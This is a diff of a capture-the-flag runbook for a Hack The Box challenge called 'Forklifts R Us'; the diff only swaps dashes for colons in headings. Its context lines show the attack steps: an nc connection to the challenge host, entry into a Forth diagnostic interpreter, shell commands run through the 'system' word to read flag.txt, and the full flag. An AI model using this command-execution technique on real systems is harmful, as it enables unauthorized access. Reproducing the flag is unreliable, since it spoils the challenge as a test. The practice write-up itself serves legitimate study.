@@ -1,8 +1,8 @@
-# RUNBOOK — Forklifts R Us (HTB Challenge)
+# RUNBOOK :  Forklifts R Us (HTB Challenge)
 **Target:** `154.57.164.68:31687`
 **Difficulty:** Easy (3.9 / 17 votes)
 **Flag:** `HTB{r3d3f1n3_r34l1ty_w1th_f0rth}`
-**Author:** ktito254 — authorized ethical-hacking practice on Hack The Box
+**Author:** ktito254 :  authorized ethical-hacking practice on Hack The Box
 
 ---
 
@@ -36,13 +36,13 @@ Management console:
 
 ## 3. Step-by-Step Procedure
 
-### Step 1 — Connect to the service
+### Step 1 :  Connect to the service
 
 ```bash
 nc 154.57.164.68 31687
 ```
 
-### Step 2 — Enter the diagnostic interpreter
+### Step 2 :  Enter the diagnostic interpreter
 
 At the menu prompt, select option `3`:
 
@@ -55,7 +55,7 @@ Use 'diag-complete' to restart forklift.
 
 The session is now inside the Forth interpreter.
 
-### Step 3 — Confirm command execution
+### Step 3 :  Confirm command execution
 
 Test that `system` is available and functional:
 
@@ -69,7 +69,7 @@ Expected output:
 ctf
 ```
 
-### Step 4 — Locate the flag
+### Step 4 :  Locate the flag
 
 Enumerate the home directory:
 
@@ -83,7 +83,7 @@ Output shows a world-readable `flag.txt` (33 bytes):
 -rw-rw-r--. 1 root root 33 Jun 21 13:13 flag.txt
 ```
 
-### Step 5 — Read the flag
+### Step 5 :  Read the flag
 
 ```
 s" cat /home/ctf/flag.txt" system
